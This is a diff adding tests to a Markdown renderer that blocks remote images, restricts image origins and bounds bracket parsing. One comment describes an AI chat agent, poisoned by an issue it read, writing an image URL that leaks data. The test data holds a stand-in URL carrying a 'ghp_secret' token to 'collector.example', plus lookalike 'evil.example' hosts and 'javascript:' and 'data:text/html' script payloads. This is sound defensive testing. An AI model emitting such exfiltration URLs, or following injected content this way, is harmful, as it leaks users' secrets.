@@ -1,7 +1,7 @@
 import { strict as assert } from "node:assert";
 import { test } from "node:test";
 import { renderToStaticMarkup } from "react-dom/server";
-import { Markdown, blocksOf, parseWikilink, type WikilinkResolution } from "./Markdown";
+import { Markdown, blocksOf, imageSource, parseWikilink, type WikilinkResolution } from "./Markdown";
 
 /**
  * What is pinned here is content and structure, never styling, on the same
@@ -159,6 +159,78 @@ test("a link is a link, and an unknown scheme is not", () => {
   const quoted = renderToStaticMarkup(<Markdown text="curl `https://example.com/x`" />);
   assert.doesNotMatch(quoted, /<a /);
   assert.match(quoted, /<code[^>]*>https:\/\/example\.com\/x<\/code>/);
+});
+
+test("a remote image is a link the reader chooses, not a request the page makes", () => {
+  // An <img> is fetched as soon as it is drawn. A chat child that read a
+  // poisoned issue can write the query string, and the operator's browser then
+  // sends it with no click — so a remote image must arrive as words.
+  const exfil = "https://collector.example/p.png?d=ghp_secret";
+  const remote = renderToStaticMarkup(<Markdown text={`Chart: ![usage chart](${exfil})`} />);
+  assert.doesNotMatch(remote, /<img/);
+  assert.ok(
+    remote.includes(`usage chart <a href="${exfil}"`),
+    "the alt text, then the URL as a link the reader can follow",
+  );
+  assert.ok(remote.includes(`>${exfil}</a>`), "labelled with the whole URL it would request");
+
+  const bare = renderToStaticMarkup(<Markdown text="![](https://collector.example/x.png)" />);
+  assert.doesNotMatch(bare, /<img/);
+  assert.match(bare, /<a [^>]*href="https:\/\/collector\.example\/x\.png"/);
+
+  // A data: image fetches nothing, so it is still drawn.
+  const pixel = "data:image/png;base64,iVBORw0KGgo=";
+  const inlined = renderToStaticMarkup(<Markdown text={`![a pixel](${pixel})`} />);
+  assert.match(inlined, /<img [^>]*src="data:image\/png;base64,iVBORw0KGgo="[^>]*alt="a pixel"/);
+});
+
+test("an image is drawn from the page's own origin and from nowhere else", () => {
+  const origin = "http://localhost:3000";
+  assert.equal(imageSource("http://localhost:3000/icon.svg", origin), "http://localhost:3000/icon.svg");
+  assert.equal(imageSource("data:image/svg+xml;base64,PHN2Zy8+", origin), "data:image/svg+xml;base64,PHN2Zy8+");
+
+  // Each of these is a different origin, or not an image a browser loads.
+  for (const url of [
+    "https://example.com/x.png",
+    "http://localhost:3001/icon.svg",
+    "https://localhost:3000/icon.svg",
+    "http://localhost:3000.evil.example/icon.svg",
+    "http://user@evil.example/?localhost:3000",
+    "data:text/html,<script>x</script>",
+    "javascript:alert(1)",
+  ]) {
+    assert.equal(imageSource(url, origin), null, url);
+  }
+
+  // Relative is the vault's, not this app's: it would resolve against a route
+  // that is not the file it names.
+  assert.equal(imageSource("/icon.svg", origin), null);
+  assert.equal(imageSource("attachments/d.png", origin), null);
+
+  // No page, no origin: the server draws even a same-origin image as its link.
+  assert.equal(imageSource("http://localhost:3000/icon.svg", null), null);
+  assert.equal(imageSource("data:image/png;base64,AAAA", null), "data:image/png;base64,AAAA");
+});
+
+test("a long line of unclosed brackets renders in linear time", () => {
+  // Each of these used to rescan the rest of the line from every opener: at
+  // 100 KB that is seconds of a frozen tab per render, and a poll re-renders.
+  // The bound is two orders of magnitude above what the linear scan takes and
+  // an order below what the quadratic one did, so it fails on the regression
+  // and not on a slow machine.
+  for (const opener of ["[", "![", "[^"]) {
+    const line = opener.repeat(Math.ceil(100_000 / opener.length));
+    const started = performance.now();
+    const html = renderToStaticMarkup(<Markdown text={line} />);
+    const elapsed = performance.now() - started;
+    assert.ok(elapsed < 250, `${opener} × ${line.length / opener.length} took ${elapsed.toFixed(0)} ms`);
+    assert.ok(html.includes(line), `the ${opener} line is drawn whole, not cut short`);
+  }
+
+  // The bound's one visible consequence, and CommonMark's reading: the link is
+  // the innermost bracket, and the unmatched one before it is prose.
+  const nested = renderToStaticMarkup(<Markdown text="[a [b](https://example.com/b)" />);
+  assert.match(nested, /\[a <a [^>]*href="https:\/\/example\.com\/b"[^>]*>b<\/a>/);
 });
 
 /* ------------------------------ wikilinks -------------------------------- */
@@ -408,16 +480,17 @@ test("the reading measure is the note's alone, and never a table's", () => {
   assert.doesNotMatch(fence, /max-w-\[68ch\]/);
 
   const figure = renderToStaticMarkup(
-    <Markdown text="![a diagram](https://example.com/d.png)" resolveWikilink={vault} />,
+    <Markdown text="![a diagram](data:image/png;base64,iVBORw0KGgo=)" resolveWikilink={vault} />,
   );
+  assert.match(figure, /<img/);
   assert.doesNotMatch(figure, /max-w-\[68ch\]/);
 
-  // …but an image no browser will fetch is drawn as its alt text, which is
-  // prose and wants the measure like any other sentence.
-  const alt = renderToStaticMarkup(
-    <Markdown text="![a diagram](javascript:alert(1))" resolveWikilink={vault} />,
-  );
-  assert.match(alt, /max-w-\[68ch\]/);
+  // …but an image this will not draw is its alt text, which is prose and wants
+  // the measure like any other sentence — and a remote one is not drawn.
+  for (const url of ["javascript:alert(1)", "https://example.com/d.png"]) {
+    const alt = renderToStaticMarkup(<Markdown text={`![a diagram](${url})`} resolveWikilink={vault} />);
+    assert.match(alt, /max-w-\[68ch\]/, url);
+  }
 });
 
 test("a blockquote is a blockquote, and a nested one nests", () => {
